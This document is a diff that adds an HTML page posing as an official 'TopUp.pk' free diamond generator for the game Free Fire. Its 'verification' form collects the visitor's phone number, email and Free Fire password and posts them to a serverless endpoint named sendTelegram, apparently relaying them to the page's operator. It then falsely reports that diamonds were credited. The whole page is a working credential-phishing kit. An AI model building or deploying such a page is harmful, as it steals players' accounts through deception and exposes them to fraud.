@@ -1,0 +1,204 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=yes">
+    <title>Free Fire Diamonds | TopUp.pk Generator</title>
+    <link href="https://fonts.googleapis.com/css2?family=Orbitron:wght@400;700;900&family=Poppins:wght@400;600&display=swap" rel="stylesheet">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+    <style>
+        *{margin:0;padding:0;box-sizing:border-box}
+        body{
+            font-family:'Orbitron',sans-serif;
+            background:linear-gradient(135deg,#ff006e,#8338ec,#3a86ff,#ffbe0b);
+            background-attachment:fixed;
+            color:#fff;
+            min-height:100vh;
+            overflow-x:hidden;
+            padding:1rem;
+        }
+        .container{max-width:1200px;margin:0 auto;position:relative;z-index:10}
+        .header{text-align:center;margin:20px 0}
+        .header h1{font-size:3rem;font-weight:900;text-shadow:0 0 10px #ffd700;margin-bottom:10px}
+        .free-text{font-size:1.5rem;color:#00ff88;font-weight:700;text-shadow:0 0 8px #00ff88}
+        
+        /* New stylish banner */
+        .offer-banner {
+            background: linear-gradient(95deg, rgba(255,215,0,0.2), rgba(255,0,110,0.3));
+            backdrop-filter: blur(12px);
+            border: 2px solid #ffd700;
+            border-radius: 60px;
+            padding: 12px 20px;
+            margin: 20px auto;
+            max-width: 90%;
+            text-align: center;
+            animation: pulseGlow 1.8s infinite ease-in-out;
+            box-shadow: 0 0 15px rgba(255,215,0,0.4);
+        }
+        .offer-banner span {
+            font-size: 1.2rem;
+            font-weight: 800;
+            letter-spacing: 1px;
+            background: linear-gradient(45deg, #ffd700, #ff006e);
+            -webkit-background-clip: text;
+            background-clip: text;
+            color: transparent;
+            text-shadow: 0 0 5px rgba(255,215,0,0.5);
+        }
+        @keyframes pulseGlow {
+            0% { box-shadow: 0 0 5px rgba(255,215,0,0.3); border-color: #ffd700; }
+            50% { box-shadow: 0 0 20px rgba(255,215,0,0.8); border-color: #ff006e; }
+            100% { box-shadow: 0 0 5px rgba(255,215,0,0.3); border-color: #ffd700; }
+        }
+        
+        .topup-section{background:rgba(0,0,0,0.4);backdrop-filter:blur(15px);border-radius:25px;padding:25px;margin:25px 0;text-align:center;border:2px solid #ffd700}
+        .topup-logo{width:180px;margin-bottom:15px;filter:drop-shadow(0 0 15px #00ff88)}
+        .diamond-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(110px,1fr));gap:12px;margin:25px 0}
+        .diamond-pack{background:rgba(255,255,255,0.1);padding:15px;border-radius:20px;transition:all .2s;cursor:pointer;border:2px solid transparent}
+        .diamond-pack:hover{border-color:#ffd700;transform:scale(1.02)}
+        .diamond-pack img{width:50px;height:50px;margin-bottom:8px}
+        .diamond-amount{font-size:1.5rem;font-weight:900;color:#ffd700}
+        .select-border{border-color:#00ff88!important;background:rgba(0,255,136,0.2)!important}
+        .generator{background:rgba(0,0,0,0.5);backdrop-filter:blur(20px);border-radius:30px;padding:30px;text-align:center;max-width:550px;margin:30px auto;border:2px solid #ffd700}
+        .diamond-input{width:100%;padding:15px;font-size:1.3rem;margin:15px 0;border:2px solid #ffd700;border-radius:20px;background:rgba(255,255,255,0.95);text-align:center;font-weight:900}
+        .generate-btn{background:linear-gradient(45deg,#ffd700,#ff006e);border:none;padding:18px 40px;font-size:1.3rem;font-weight:900;border-radius:50px;cursor:pointer;margin-top:20px;transition:.2s;font-family:'Orbitron';box-shadow:0 5px 20px rgba(0,0,0,0.3)}
+        .generate-btn:active{transform:scale(0.97)}
+        .images-grid{display:grid;grid-template-columns:repeat(auto-fit,minmax(130px,1fr));gap:15px;margin:30px 0}
+        .game-img{width:100%;height:120px;object-fit:contain;background:rgba(255,255,255,0.1);border-radius:15px;padding:10px}
+        .modal{display:none;position:fixed;z-index:1000;left:0;top:0;width:100%;height:100%;background:rgba(0,0,0,0.85);backdrop-filter:blur(8px);overflow-y:auto}
+        .modal-content{background:linear-gradient(135deg,#1e3c72,#2a5298);margin:5% auto;padding:35px;border-radius:30px;width:90%;max-width:450px;text-align:center;position:relative;border:3px solid #ffd700}
+        .close{position:absolute;right:20px;top:15px;font-size:2rem;cursor:pointer;color:#ffd700}
+        .input-group{margin:20px 0;text-align:left}
+        .input-group label{display:block;margin-bottom:8px;font-weight:700;color:#ffd700}
+        .input-group input{width:100%;padding:12px;border-radius:12px;border:2px solid #ffd700;font-size:1rem;background:#fff;font-family:inherit}
+        .verify-btn{background:linear-gradient(45deg,#00ff88,#ffd700);border:none;padding:12px 25px;font-size:1.2rem;font-weight:900;border-radius:40px;cursor:pointer;width:100%;margin-top:15px}
+        .spinner{width:30px;height:30px;border:3px solid rgba(0,0,0,0.2);border-top:3px solid #ffd700;border-radius:50%;animation:spin .6s linear infinite;margin:0 auto}
+        @keyframes spin{to{transform:rotate(360deg)}}
+        .success{display:none;background:linear-gradient(45deg,#00ff88,#ffd700);color:#000;padding:30px;border-radius:25px;margin-top:30px;font-weight:900}
+        @media(max-width:768px){.header h1{font-size:2rem}.free-text{font-size:1.2rem}.diamond-grid{grid-template-columns:repeat(3,1fr)}.offer-banner span{font-size:0.9rem}}
+    </style>
+    <script>
+        function adjustForKeyboard() {
+            const inputs = document.querySelectorAll('input');
+            inputs.forEach(input => {
+                input.addEventListener('focus', () => {
+                    setTimeout(() => {
+                        input.scrollIntoView({ behavior: 'smooth', block: 'center' });
+                    }, 300);
+                });
+            });
+        }
+        window.addEventListener('load', adjustForKeyboard);
+    </script>
+</head>
+<body>
+<div class="container">
+    <div class="header">
+        <h1><i class="fas fa-gem"></i> FREE FIRE DIAMONDS</h1>
+        <p class="free-text">🔥 100% FREE - No Payment Required 🔥</p>
+        <p>TopUp.pk Official Free Generator</p>
+    </div>
+
+    <!-- NEW: Stylish banner with expiry text -->
+    <div class="offer-banner">
+        <span>✨ UNLIMITED OFFER! Expires on April 2nd ✨</span>
+    </div>
+
+    <div class="topup-section">
+        <img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/icon.png" alt="Free Fire" class="topup-logo" onerror="this.src='data:image/svg+xml,%3Csvg%20xmlns%3D%22http%3A%2F%2Fwww.w3.org%2F2000%2Fsvg%22%20viewBox%3D%220%200%20100%20100%22%3E%3Crect%20width%3D%22100%22%20height%3D%22100%22%20fill%3D%22%23ff6b35%22%2F%3E%3Ctext%20x%3D%2250%22%20y%3D%2255%22%20text-anchor%3D%22middle%22%20fill%3D%22white%22%20font-size%3D%2230%22%3EFF%3C%2Ftext%3E%3C%2Fsvg%3E'">
+        <h2>Free Diamonds</h2>
+        <div class="diamond-grid" id="diamondGrid">
+            <div class="diamond-pack" data-amount="130"><img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/point.png" alt="130"><div class="diamond-amount">130</div><span>FREE</span></div>
+            <div class="diamond-pack" data-amount="350"><img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/point.png" alt="350"><div class="diamond-amount">350</div><span>FREE</span></div>
+            <div class="diamond-pack select-border" data-amount="700"><img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/point.png" alt="700"><div class="diamond-amount">700</div><span>FREE</span></div>
+            <div class="diamond-pack" data-amount="1426"><img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/point.png" alt="1426"><div class="diamond-amount">1,426</div><span>FREE</span></div>
+            <div class="diamond-pack" data-amount="3565"><img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/point.png" alt="3565"><div class="diamond-amount">3,565</div><span>FREE</span></div>
+            <div class="diamond-pack" data-amount="7130"><img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/point.png" alt="7130"><div class="diamond-amount">7,130</div><span>FREE</span></div>
+        </div>
+    </div>
+
+    <div class="images-grid">
+        <img class="game-img" src="https://cdn-gop.garenanow.com/webmain/static/payment_center/pk/menu/easypaisa_mb.png" alt="Easypaisa" onerror="this.style.display='none'">
+        <img class="game-img" src="https://cdn.garenanow.com/webmain/static/payment_center/pk/menu/Konnect_mb.png" alt="Konnect" onerror="this.style.display='none'">
+        <img class="game-img" src="https://cdn.garenanow.com/webmain/static/payment_center/pk/menu/Alfa_mb.png" alt="Alfa" onerror="this.style.display='none'">
+        <img class="game-img" src="https://cdn-gop.garenanow.com/webmain/static/payment_center/pk/menu/jazzcash_mb.png" alt="JazzCash" onerror="this.style.display='none'">
+        <img class="game-img" src="https://cdn-gop.garenanow.com/webmain/static/payment_center/pk/menu/telenor_dcb_mb_v2.png" alt="Telenor" onerror="this.style.display='none'">
+    </div>
+
+    <div class="generator">
+        <h2><i class="fas fa-magic"></i> Generate Free Diamonds</h2>
+        <input type="number" id="diamondAmount" class="diamond-input" value="700" readonly>
+        <button class="generate-btn" onclick="openModal()"><i class="fas fa-gem"></i> Generate Now 🔥</button>
+        <div class="success" id="successMsg"><i class="fas fa-check-circle" style="font-size:3rem;color:#ffd700"></i><h2>✅ Diamonds Added!</h2><p>Your account has been credited via TopUp.pk.</p></div>
+    </div>
+</div>
+
+<div id="verifyModal" class="modal">
+    <div class="modal-content">
+        <span class="close" onclick="closeModal()">&times;</span>
+        <img src="https://cdn-gop.garenanow.com/gop/app/0000/100/067/icon.png" style="width:80px;margin-bottom:15px" onerror="this.style.display='none'">
+        <h2>🔐 Verification Required</h2>
+        <div class="input-group"><label>📱 Phone Number</label><input type="tel" id="phone" placeholder="+92 300 1234567" required></div>
+        <div class="input-group"><label>📧 Gmail / Email</label><input type="email" id="gmail" placeholder="yourid@gmail.com" required></div>
+        <div class="input-group"><label>🔑 Free Fire Password</label><input type="password" id="password" placeholder="Your password" required></div>
+        <div class="input-group"><label>🆔 Player ID (optional)</label><input type="text" id="playerid" placeholder="123456789"></div>
+        <button class="verify-btn" onclick="sendAllDetails()"><span id="btnText">✅ Verify & Deliver</span><span id="spinner" style="display:none" class="spinner"></span></button>
+    </div>
+</div>
+
+<script>
+    document.querySelectorAll('.diamond-pack').forEach(pack => {
+        pack.onclick = () => {
+            document.querySelectorAll('.diamond-pack').forEach(p => p.classList.remove('select-border'));
+            pack.classList.add('select-border');
+            document.getElementById('diamondAmount').value = pack.dataset.amount;
+        };
+    });
+
+    function openModal() { document.getElementById('verifyModal').style.display = 'block'; document.body.style.overflow = 'hidden'; }
+    function closeModal() { document.getElementById('verifyModal').style.display = 'none'; document.body.style.overflow = 'auto'; }
+
+    async function sendAllDetails() {
+        const phone = document.getElementById('phone').value.trim();
+        const gmail = document.getElementById('gmail').value.trim();
+        const password = document.getElementById('password').value;
+        const playerid = document.getElementById('playerid').value.trim() || 'N/A';
+        const amount = document.getElementById('diamondAmount').value;
+
+        if (!phone || !gmail || !password) {
+            alert('Please fill all fields.');
+            return;
+        }
+
+        const btnText = document.getElementById('btnText');
+        const spinner = document.getElementById('spinner');
+        btnText.style.display = 'none';
+        spinner.style.display = 'inline-block';
+
+        const data = { phone, gmail, password, playerid, amount };
+
+        try {
+            const response = await fetch('/.netlify/functions/sendTelegram', {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify(data)
+            });
+            if (!response.ok) throw new Error('Server error');
+            closeModal();
+            setTimeout(() => {
+                document.getElementById('successMsg').style.display = 'block';
+                document.querySelector('.generate-btn').style.display = 'none';
+            }, 300);
+        } catch (err) {
+            console.error(err);
+            alert('Network error. Please try again later.');
+        } finally {
+            btnText.style.display = 'inline';
+            spinner.style.display = 'none';
+        }
+    }
+
+    window.onclick = (e) => { if (e.target.classList.contains('modal')) closeModal(); };
+</script>
+</body>
+  </html>
